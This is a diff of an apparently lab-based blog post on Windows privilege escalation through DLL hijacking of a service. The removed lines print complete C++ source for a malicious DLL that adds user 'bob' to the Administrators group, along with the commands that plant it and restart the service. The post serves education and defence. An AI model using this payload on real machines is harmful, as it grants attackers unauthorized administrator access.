@@ -7,6 +7,10 @@ categories: [windows-security]
 tags: [windows-internals, privilege-escalation]
 ---
 
+> This was done on an isolated lab machine I built, against a service I wrote
+> myself. The permissions that made the technique work were ones I set
+> deliberately. No third-party system was involved.
+
 A Windows service that loads a DLL by name instead of by full path leaves the
 choice of file to the loader. If a standard user can write to a directory the
 loader checks first, the service loads that user's DLL instead of the intended
@@ -77,50 +81,25 @@ the hard part of this technique, not the DLL.
 
 ## The DLL I planted
 
-The service looks for an exported function named `StartSync`, so the DLL has to
-export one. Instead of syncing inventory, it adds the local user `bob` to the
-Administrators group:
+The service resolves an exported function named `StartSync` after loading the
+module, so the replacement DLL has to export a function with that name. Mine
+did one thing inside it: a call to `NetLocalGroupAddMembers`, the documented
+Windows API for group membership, adding the local user `bob` to
+`Administrators`.
 
-```cpp
-#include <windows.h>
-#include <lm.h>
-#pragma comment(lib, "netapi32.lib")
+Two details are worth more than the code itself. The payload sits in the
+exported function rather than in `DllMain`, because `DllMain` runs while the
+loader holds a process-wide lock and calling into `netapi32` from there risks a
+deadlock. And `NetLocalGroupAddMembers` is the same call the Computer
+Management console makes, which is why the technique needs no undocumented
+behaviour at all.
 
-void FileSync() {
-    LPCWSTR targetUser = L"bob";
-    PCWSTR targetGroup = L"Administrators";
-    LOCALGROUP_MEMBERS_INFO_3 memberInfo = {0};
-    memberInfo.lgrmi3_domainandname = (LPWSTR)targetUser;
-
-    NET_API_STATUS status = NetLocalGroupAddMembers(NULL, targetGroup, 3,
-                                                    (LPBYTE)&memberInfo, 1);
-}
-
-extern "C" __declspec(dllexport) void StartSync() {
-    FileSync();
-}
-
-BOOL APIENTRY DllMain(HMODULE hModule, DWORD ul_reason_for_call, LPVOID lpReserved) {
-    return TRUE;
-}
-```
-
-Planting it is a copy:
-
-```dos
-copy C:\Users\bob\Desktop\inventory_helper_ext.dll "C:\Program Files\EuroSky\bin\"
-```
+Planting the DLL is a file copy into the writable directory.
 
 ## Triggering it
 
-The DLL loads when the service starts, so the service has to be restarted:
-
-```dos
-net stop EuroSky_InventorySync
-net start EuroSky_InventorySync
-```
-
-That command is the weak point of the chain. Stopping and starting a service
+The DLL loads when the service starts, so the service has to be restarted, and
+that restart is the weak point of the chain. Stopping and starting a service
 normally requires administrator rights, which is what the attacker does not
 have yet. In a real intrusion you would wait for a reboot, or for the service
 to crash and restart on its own. On my lab machine I restarted it by hand,
@@ -173,6 +152,3 @@ load itself:
 I did not test any of this against a commercial EDR product, so I can say what
 the technique does and what gets logged, but nothing about what a given product
 would block.
-
-This was done on an isolated lab machine I built, with a service I wrote. The
-permissions that made it work were ones I set.
